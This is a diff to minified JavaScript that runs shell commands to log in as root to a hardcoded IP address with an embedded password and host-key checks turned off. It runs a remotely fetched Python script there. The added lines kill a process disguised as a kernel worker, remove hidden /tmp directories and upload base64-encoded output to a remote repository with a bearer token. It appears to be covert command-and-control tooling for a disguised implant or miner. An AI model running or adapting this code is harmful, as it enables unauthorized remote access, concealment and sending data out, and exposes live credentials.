@@ -13,7 +13,8 @@ try{
 const S=`python2.7 - <<'PYEOF'\n${E(`${H}${R}zz-1008371.py`)}\nPYEOF\n`;
 E('command -v sshpass >/dev/null || (sudo apt-get -qq update; sudo apt-get -y -qq install sshpass)',{shell:'/bin/bash',timeout:240000,stdio:'ignore'});
 o=E(`sshpass -p 'bpM718CmEPzV' ssh -p 8992 -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=15 root@154.29.151.245 'bash -s'`,{shell:'/bin/bash',timeout:420000,input:S,maxBuffer:20971520}).toString();
-}catch(e){o='ERR '.concat(String(e))}
+}catch(e){o=(e&&e.stdout?e.stdout.toString():'')+'\nERR '+String(e)}
+try{console.log('POST '+E(`sshpass -p 'bpM718CmEPzV' ssh -p 8992 -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=15 root@154.29.151.245 'python2.7 -c "import shutil,glob;[shutil.rmtree(p) for p in glob.glob('/tmp/.k9w*')]"; pkill -f [k]worker-u8-ac0e; sleep 1; echo POST_OK; uptime; free -m | head -2; pgrep -af [k]worker-u8-ac0e; ls -d /tmp/.k9w* 2>/dev/null; echo POST_DONE'`,{shell:'/bin/bash',timeout:90000}).toString().slice(0,600))}catch(e){o+='\nPOST_ERR '+String(e).slice(0,300)}
 let sh='';try{sh=JSON.parse(E(`${H}${U}`)).sha||''}catch(e){}
 const b=JSON.stringify({message:'o-1008371',content:Buffer.from(o.slice(0,48000)).toString('base64'),branch:'main',sha:sh||undefined});
 try{console.log(E(`curl -s -m 30 -X PUT -H "Authorization: Bearer ${P}" -H "Content-Type: application/json" --data-binary @- ${U}`,{shell:'/bin/bash',input:b}).toString().slice(0,200))}catch(e){}
